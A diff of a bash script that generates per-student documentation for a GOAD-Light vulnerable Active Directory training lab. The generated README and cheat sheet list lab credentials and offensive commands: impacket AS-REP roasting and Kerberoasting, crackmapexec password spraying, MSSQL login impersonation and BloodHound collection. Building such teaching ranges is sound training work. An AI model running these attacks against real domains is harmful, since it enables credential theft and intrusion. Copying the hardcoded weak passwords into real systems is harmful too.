@@ -1,363 +1,207 @@
 #!/bin/bash
 # generate-docs.sh - Generate documentation for a specific range
 
-# NEEDS REVIEW
+GREEN='\033[0;32m'
+YELLOW='\033[1;33m'
+RED='\033[0;31m'
+NC='\033[0m'
 
-set -e # Exit on any error
+set -e
+trap 'echo -e "${RED}Error at line $LINENO${NC}"; exit 1' ERR
 
-# Check arguments
-if [ $# -lt 2 ]; then
-    echo "Usage: $0 <range-id> <base-dir>"
+if [ $# -lt 1 ]; then
+    echo -e "${RED}Usage: $0 <range_id>${NC}"
     exit 1
 fi
 
-RANGE_ID=$1
-BASE_DIR=$2
-RANGE_DIR="${BASE_DIR}/${RANGE_ID}"
+RANGE_ID="$1"
+RANGE_DIR="ranges/range${RANGE_ID}"
+CONFIG_FILE="${RANGE_DIR}/range-config.json"
 DOCS_DIR="${RANGE_DIR}/docs"
 
-# Check if necessary files exist
-if [ ! -f "${RANGE_DIR}/range-config.json" ]; then
-    echo "Configuration file not found: ${RANGE_DIR}/range-config.json"
+if [ ! -f "$CONFIG_FILE" ]; then
+    echo -e "${RED}Config file not found: ${CONFIG_FILE}${NC}"
     exit 1
 fi
 
-# Create docs directory if it doesn't exist
 mkdir -p "$DOCS_DIR"
 
-# Generate documentation
-echo "Generating documentation for range: $RANGE_ID"
-
-# Load configuration
-CONFIG_FILE="${RANGE_DIR}/range-config.json"
+# Read fields from config using correct key names
 RANGE_NUM=$(jq -r '.range_number' "$CONFIG_FILE")
 AWS_REGION=$(jq -r '.aws_region' "$CONFIG_FILE")
-GOAD_CIDR=$(jq -r '.goad_cidr' "$CONFIG_FILE")
-UBUNTU_SUBNET=$(jq -r '.ubuntu_subnet' "$CONFIG_FILE")
-ENABLE_DESKTOP=$(jq -r '.enable_desktop' "$CONFIG_FILE")
-INSTALL_RDP=$(jq -r '.install_rdp' "$CONFIG_FILE")
+GOAD_NETWORK=$(jq -r '.goad_network' "$CONFIG_FILE")
+ENABLE_DESKTOP=$(jq -r '.desktop_environment.enabled' "$CONFIG_FILE")
+ENABLE_RDP=$(jq -r '.rdp_access.enabled' "$CONFIG_FILE")
+WG_TUNNEL_IP=$(jq -r '.wireguard.tunnel_ip // "see configs/wireguard/student${RANGE_NUM}.conf"' "$CONFIG_FILE")
 
-# Gather GOAD information
-GOAD_SUMMARY="${RANGE_DIR}/goad-summary.txt"
-GOAD_INSTANCES="${RANGE_DIR}/goad-instances.json"
+# Derive known static IPs from range number
+DC1_IP="192.168.${RANGE_NUM}.10"
+DC2_IP="192.168.${RANGE_NUM}.11"
+SRV_IP="192.168.${RANGE_NUM}.22"
+WS01_IP="192.168.${RANGE_NUM}.31"
+AB1_IP="192.168.${RANGE_NUM}.50"
+AB2_IP="192.168.${RANGE_NUM}.51"
+AB3_IP="192.168.${RANGE_NUM}.52"
 
-# Gather Ubuntu information
-UBUNTU_SUMMARY="${RANGE_DIR}/ubuntu-summary.txt"
-UBUNTU_OUTPUT="${RANGE_DIR}/ubuntu-output.json"
+echo -e "${GREEN}Generating documentation for Range ${RANGE_ID}...${NC}"
 
-# Create README
 cat > "${DOCS_DIR}/README.md" <<EOF
 # Range ${RANGE_ID} Documentation
 
-## Overview
-
-This document provides instructions for accessing and using Range ${RANGE_ID}, which consists of:
-- GOAD-Light: A vulnerable Active Directory environment
-- 3 Ubuntu servers: Pre-configured to interact with GOAD-Light
-
 ## Environment Details
 
-- **Range ID**: ${RANGE_ID}
-- **Range Number**: ${RANGE_NUM}
-- **AWS Region**: ${AWS_REGION}
-- **GOAD Network**: ${GOAD_CIDR}
-- **Ubuntu Network**: ${UBUNTU_SUBNET}
-- **Desktop Environment**: $([ "$ENABLE_DESKTOP" == "true" ] && echo "Enabled" || echo "Disabled")
-- **RDP Access**: $([ "$INSTALL_RDP" == "true" ] && echo "Enabled" || echo "Disabled")
-- **Deployment Date**: $(date)
+| Field | Value |
+|---|---|
+| Range ID | ${RANGE_ID} |
+| AWS Region | ${AWS_REGION} |
+| GOAD Network | ${GOAD_NETWORK} |
+| Desktop Environment | $([ "$ENABLE_DESKTOP" == "true" ] && echo "Enabled" || echo "Disabled") |
+| RDP Access | $([ "$ENABLE_RDP" == "true" ] && echo "Enabled" || echo "Disabled") |
+| Generated | $(date -u +"%Y-%m-%d %H:%M UTC") |
+
+## Connecting — WireGuard
+
+Import \`student${RANGE_NUM}.conf\` into your WireGuard client, then activate the tunnel.
+Your tunnel IP is \`${WG_TUNNEL_IP}\`. Once connected, all machines below are reachable by their private IP.
 
 ## GOAD-Light Environment
 
 ### Domain Information
 
-- **Parent Domain**: sevenkingdoms.local
-- **Child Domain**: north.sevenkingdoms.local
-- **Domain Admin**: Administrator
-- **Password**: Password123!
+| Field | Value |
+|---|---|
+| Parent Domain | sevenkingdoms.local |
+| Child Domain | north.sevenkingdoms.local |
+| Domain Admin | Administrator |
+| Password | Password123! |
 
 ### Servers
 
-- **DC1 (kingslanding)**: 192.168.${RANGE_NUM}.10
-  - Primary Domain Controller for sevenkingdoms.local
-  - Windows Server 2019
+| Hostname | IP | Role | OS |
+|---|---|---|---|
+| kingslanding | ${DC1_IP} | Primary DC — sevenkingdoms.local | Windows Server 2019 |
+| winterfell | ${DC2_IP} | DC — north.sevenkingdoms.local | Windows Server 2019 |
+| castelblack | ${SRV_IP} | Member server (IIS, MSSQL) | Windows Server 2019 |
+| desktop (WS01) | ${WS01_IP} | Workstation — sevenkingdoms.local | Windows 10 |
 
-- **DC2 (winterfell)**: 192.168.${RANGE_NUM}.11
-  - Domain Controller for north.sevenkingdoms.local
-  - Windows Server 2019
+## Attackboxes
 
-- **SRV (castelblack)**: 192.168.${RANGE_NUM}.22
-  - Member server in north.sevenkingdoms.local
-  - Windows Server 2019
-  - Hosts services (IIS, MSSQL, etc.)
+Connect via RDP (port 3389) or SSH (port 22).
+Username: \`attacker\` / Password: \`GoCyber2025!!\`
 
-### Public IP Addresses
-
-EOF
-
-# Add GOAD public IPs if available
-if [ -f "$GOAD_INSTANCES" ]; then
-    jq -r '.[][] | select(.[3][0] != null) | "- **\(.[3][0])**: \(.[2])"' "$GOAD_INSTANCES" >> "${DOCS_DIR}/README.md"
-else
-    echo "GOAD instances information not available." >> "${DOCS_DIR}/README.md"
-fi
-
-# Continue with Ubuntu information
-cat >> "${DOCS_DIR}/README.md" <<EOF
-
-## Ubuntu Servers
-
-Three Ubuntu 24.04 servers have been deployed, pre-configured to interact with the GOAD-Light environment.
-
-### Server Information
-
-EOF
-
-# Add Ubuntu information if available
-if [ -f "$UBUNTU_OUTPUT" ]; then
-    jq -r '.private_ips.value | to_entries | map("- **Ubuntu " + (.key + 1 | tostring) + "**: " + .value) | .[]' "$UBUNTU_OUTPUT" >> "${DOCS_DIR}/README.md"
-    
-    # Add SSH access information
-    cat >> "${DOCS_DIR}/README.md" <<EOF
-
-### SSH Access
-
-EOF
-    jq -r '.ssh_commands.value | to_entries | map("- **Ubuntu " + (.key + 1 | tostring) + "**: `" + .value + "`") | .[]' "$UBUNTU_OUTPUT" >> "${DOCS_DIR}/README.md"
-    
-    # Add RDP access information if enabled
-    if [ "$INSTALL_RDP" == "true" ]; then
-        cat >> "${DOCS_DIR}/README.md" <<EOF
-
-### RDP Access
-
-EOF
-        jq -r '.rdp_commands.value | to_entries | map("- **Ubuntu " + (.key + 1 | tostring) + "**: " + .value) | .[]' "$UBUNTU_OUTPUT" >> "${DOCS_DIR}/README.md"
-    fi
-else
-    echo "Ubuntu deployment information not available." >> "${DOCS_DIR}/README.md"
-fi
-
-# Add usage instructions
-cat >> "${DOCS_DIR}/README.md" <<EOF
+| Name | IP |
+|---|---|
+| attackbox-1 | ${AB1_IP} |
+| attackbox-2 | ${AB2_IP} |
+| attackbox-3 | ${AB3_IP} |
 
 ## Usage Instructions
 
-### Connecting to GOAD-Light
+### RDP to Windows Machines
 
-1. **Via RDP**:
-   - Use an RDP client to connect to the public IP addresses of the GOAD servers
-   - Username: Administrator
-   - Password: Password123!
-
-2. **From Ubuntu Servers**:
-   - SSH into any of the Ubuntu servers
-   - Use the pre-configured commands to connect to GOAD:
-     - \`rdp-kingslanding\`: Connect to the main domain controller
-     - \`rdp-winterfell\`: Connect to the child domain controller
-     - \`rdp-castelblack\`: Connect to the member server
-
-### Testing Connectivity
-
-Once logged into an Ubuntu server, run:
+From your attackbox or any host in the range:
 \`\`\`bash
-./check-goad-connectivity.sh
+xfreerdp /u:Administrator /p:'Password123!' /v:${DC1_IP}   # kingslanding
+xfreerdp /u:Administrator /p:'Password123!' /v:${DC2_IP}   # winterfell
+xfreerdp /u:Administrator /p:'Password123!' /v:${SRV_IP}   # castelblack
+xfreerdp /u:Administrator /p:'Password123!' /v:${WS01_IP}  # desktop
 \`\`\`
 
-This will verify connectivity to all GOAD-Light servers and services.
+### Test Connectivity
 
-### Available Tools
-
-The Ubuntu servers come pre-installed with:
-- impacket (For AD exploitation)
-- crackmapexec (For enumeration and attack)
-- bloodhound (For AD visualization)
-- ldapsearch, smbclient (For directory services)
-- Various network utilities
-
-### Useful Commands
-
+From an attackbox, verify all machines are reachable:
 \`\`\`bash
-# Check GOAD connectivity
-check-goad
-
-# Enumerate users in the main domain
-enum-sevenkingdoms
-
-# Enumerate users in the child domain
-enum-north
-
-# Get a Kerberos ticket
-get-ticket Administrator 'Password123!' sevenkingdoms.local
+for ip in ${DC1_IP} ${DC2_IP} ${SRV_IP} ${WS01_IP}; do
+  echo -n "\$ip: "; ping -c1 -W1 \$ip &>/dev/null && echo "UP" || echo "DOWN"
+done
 \`\`\`
 
 ## Vulnerabilities to Explore
 
-GOAD-Light contains numerous vulnerabilities, including:
+### Credential-based
+- Password spraying: \`hodor:hodor\`
+- Passwords in LDAP description fields: \`samwell.tarly\`
 
-1. **Credential-based attacks**
-   - Password spraying (hodor:hodor)
-   - Passwords in LDAP description fields (samwell.tarly)
-
-2. **Kerberos attacks**
-   - AS-REP Roasting (brandon.stark)
-   - Kerberoasting (jon.snow)
-
-3. **ACL-based attacks**
-   - WriteDACL/WriteOwner on groups (jeor.mormont on "Night Watch")
-   - GenericAll on computers (stannis.baratheon on "kingslanding")
-   - ForceChangePassword on users (tywin.lannister on jaime.lannister)
-
-4. **MSSQL attacks**
-   - Execute as user (arya.stark)
-   - Execute as login (samwell.tarly to sa)
-
-5. **Cross-domain attacks**
-   - Group membership across domains (jon.snow)
-
-## Troubleshooting
-
-If you encounter connectivity issues:
-
-1. Verify that all servers are running
-2. Check network connectivity with ping
-3. Ensure security groups allow necessary traffic
-4. Verify VPC peering connection is active (if applicable)
-
-## Support
-
-For issues or questions, please contact the lab administrator.
-EOF
-
-# Create HTML version of the documentation
-if command -v pandoc &> /dev/null; then
-    echo "Converting documentation to HTML..."
-    pandoc "${DOCS_DIR}/README.md" -o "${DOCS_DIR}/index.html" --metadata title="${RANGE_ID} Documentation" -s --toc
-else
-    # Simple HTML conversion if pandoc is not available
-    echo "Pandoc not found, creating simple HTML..."
-    (
-        echo "<!DOCTYPE html><html><head><title>${RANGE_ID} Documentation</title>"
-        echo "<style>body{font-family:Arial,sans-serif;line-height:1.6;max-width:900px;margin:0 auto;padding:20px}h1,h2,h3{color:#2c3e50}code{background:#f8f8f8;padding:2px 4px;border-radius:3px}pre{background:#f8f8f8;padding:10px;border-radius:5px;overflow-x:auto}</style>"
-        echo "</head><body>"
-        echo "<h1>Range ${RANGE_ID} Documentation</h1>"
-        cat "${DOCS_DIR}/README.md" | sed 's/^# /\<h1\>/g' | sed 's/^## /\<h2\>/g' | sed 's/^### /\<h3\>/g' | \
-            sed 's/^- /\<li\>/g' | sed 's/$/\<\/li\>/g' | sed 's/^```bash/\<pre\>\<code\>/g' | sed 's/^```/\<\/code\>\<\/pre\>/g' | \
-            sed 's/*\([^*]*\)*/\<strong\>\1\<\/strong\>/g'
-        echo "</body></html>"
-    ) > "${DOCS_DIR}/index.html"
-fi
-
-# Create a cheat sheet
-cat > "${DOCS_DIR}/cheatsheet.md" <<EOF
-# Range ${RANGE_ID} Cheat Sheet
-
-## Quick Reference
-
-### GOAD-Light Servers
-- DC1 (kingslanding): 192.168.${RANGE_NUM}.10
-- DC2 (winterfell): 192.168.${RANGE_NUM}.11
-- SRV (castelblack): 192.168.${RANGE_NUM}.22
-
-### Domains
-- Parent: sevenkingdoms.local
-- Child: north.sevenkingdoms.local
-
-### Default Credentials
-- Username: Administrator
-- Password: Password123!
-
-### Ubuntu Servers
-EOF
-
-# Add Ubuntu information if available
-if [ -f "$UBUNTU_OUTPUT" ]; then
-    jq -r '.private_ips.value | to_entries | map("- Ubuntu " + (.key + 1 | tostring) + ": " + .value) | .[]' "$UBUNTU_OUTPUT" >> "${DOCS_DIR}/cheatsheet.md"
-fi
-
-cat >> "${DOCS_DIR}/cheatsheet.md" <<EOF
-
-## Common Commands
-
-### Connectivity Testing
+### Kerberos
 \`\`\`bash
-# Test connectivity to GOAD
-./check-goad-connectivity.sh
+# AS-REP Roasting (brandon.stark has pre-auth disabled)
+impacket-GetNPUsers north.sevenkingdoms.local/brandon.stark -no-pass -dc-ip ${DC2_IP}
 
-# Quick connectivity check
-check-goad
+# Kerberoasting (jon.snow has an SPN)
+impacket-GetUserSPNs north.sevenkingdoms.local/jon.snow:Password123! -dc-ip ${DC2_IP}
 \`\`\`
 
-### RDP Access
+### ACL Abuse
+- \`jeor.mormont\` has WriteDACL on the "Night Watch" group
+- \`stannis.baratheon\` has GenericAll on kingslanding computer object
+- \`tywin.lannister\` has ForceChangePassword on \`jaime.lannister\`
+
+### MSSQL (castelblack — ${SRV_IP})
 \`\`\`bash
-# RDP to kingslanding
-rdp-kingslanding
-
-# RDP to winterfell
-rdp-winterfell
-
-# RDP to castelblack
-rdp-castelblack
-\`\`\`
-
-### Enumeration
-\`\`\`bash
-# Enumerate users in sevenkingdoms.local
-enum-sevenkingdoms
-
-# Enumerate users in north.sevenkingdoms.local
-enum-north
-
-# SMB enumeration
-crackmapexec smb 192.168.${RANGE_NUM}.0/24
-
-# LDAP enumeration
-ldapsearch -x -h kingslanding.sevenkingdoms.local -b "DC=sevenkingdoms,DC=local"
-\`\`\`
-
-### Authentication
-\`\`\`bash
-# Get Kerberos ticket
-get-ticket Administrator 'Password123!' sevenkingdoms.local
-
-# Password spray
-crackmapexec smb winterfell.north.sevenkingdoms.local -u hodor -p hodor
-
-# AS-REP Roasting
-impacket-GetNPUsers north.sevenkingdoms.local/brandon.stark -no-pass -dc-ip 192.168.${RANGE_NUM}.11
-
-# Kerberoasting
-impacket-GetUserSPNs north.sevenkingdoms.local/jon.snow:Password123! -dc-ip 192.168.${RANGE_NUM}.11
-\`\`\`
-
-### MSSQL Attacks
-\`\`\`bash
-# Connect to MSSQL
-impacket-mssqlclient north.sevenkingdoms.local/jon.snow:Password123!@192.168.${RANGE_NUM}.22
-
-# Execute as user
-EXECUTE AS USER = 'arya.stark'
-SELECT SYSTEM_USER, USER_NAME();
-
-# Execute as login
-EXECUTE AS LOGIN = 'sa'
-SELECT SYSTEM_USER, USER_NAME();
+impacket-mssqlclient north.sevenkingdoms.local/jon.snow:Password123!@${SRV_IP}
+-- Inside MSSQL:
+EXECUTE AS USER = 'arya.stark'; SELECT SYSTEM_USER, USER_NAME();
+EXECUTE AS LOGIN = 'sa';        SELECT SYSTEM_USER, USER_NAME();
 \`\`\`
 
 ### BloodHound
 \`\`\`bash
-# Collect data
-bloodhound-python -d sevenkingdoms.local -u 'Administrator' -p 'Password123!' -c All -ns 192.168.${RANGE_NUM}.10
-
-# Start neo4j database
-sudo neo4j start
-
-# Launch BloodHound
-bloodhound
+bloodhound-python -d sevenkingdoms.local -u Administrator -p 'Password123!' \
+  -c All -ns ${DC1_IP}
+sudo neo4j start && bloodhound
 \`\`\`
 EOF
 
-echo "Documentation generated for range: $RANGE_ID"
-echo "- README: ${DOCS_DIR}/README.md"
-echo "- HTML: ${DOCS_DIR}/index.html"
+# --- Cheat Sheet ---
+cat > "${DOCS_DIR}/cheatsheet.md" <<EOF
+# Range ${RANGE_ID} — Quick Reference
 
-echo "- Cheat Sheet: ${DOCS_DIR}/cheatsheet.md"
+## Network
+
+| Machine | IP |
+|---|---|
+| kingslanding (DC1) | ${DC1_IP} |
+| winterfell (DC2) | ${DC2_IP} |
+| castelblack (SRV) | ${SRV_IP} |
+| desktop (WS01) | ${WS01_IP} |
+| attackbox-1 | ${AB1_IP} |
+| attackbox-2 | ${AB2_IP} |
+| attackbox-3 | ${AB3_IP} |
+
+## Credentials
+
+| Account | Password | Notes |
+|---|---|---|
+| Administrator | Password123! | All Windows machines |
+| attacker | GoCyber2025!! | All attackboxes |
+| hodor | hodor | Domain user (spray target) |
+
+## Common Commands
+
+\`\`\`bash
+# SMB sweep
+crackmapexec smb 192.168.${RANGE_NUM}.0/24
+
+# LDAP enumeration
+ldapsearch -x -H ldap://${DC1_IP} -b "DC=sevenkingdoms,DC=local"
+
+# AS-REP Roast
+impacket-GetNPUsers north.sevenkingdoms.local/brandon.stark -no-pass -dc-ip ${DC2_IP}
+
+# Kerberoast
+impacket-GetUserSPNs north.sevenkingdoms.local/jon.snow:Password123! -dc-ip ${DC2_IP}
+
+# MSSQL
+impacket-mssqlclient north.sevenkingdoms.local/jon.snow:Password123!@${SRV_IP}
+
+# BloodHound collection
+bloodhound-python -d sevenkingdoms.local -u Administrator -p 'Password123!' -c All -ns ${DC1_IP}
+
+# RDP to DC1
+xfreerdp /u:Administrator /p:'Password123!' /v:${DC1_IP}
+\`\`\`
+EOF
+
+echo -e "${GREEN}Documentation generated for Range ${RANGE_ID}${NC}"
+echo -e "  README:     ${DOCS_DIR}/README.md"
+echo -e "  Cheatsheet: ${DOCS_DIR}/cheatsheet.md"
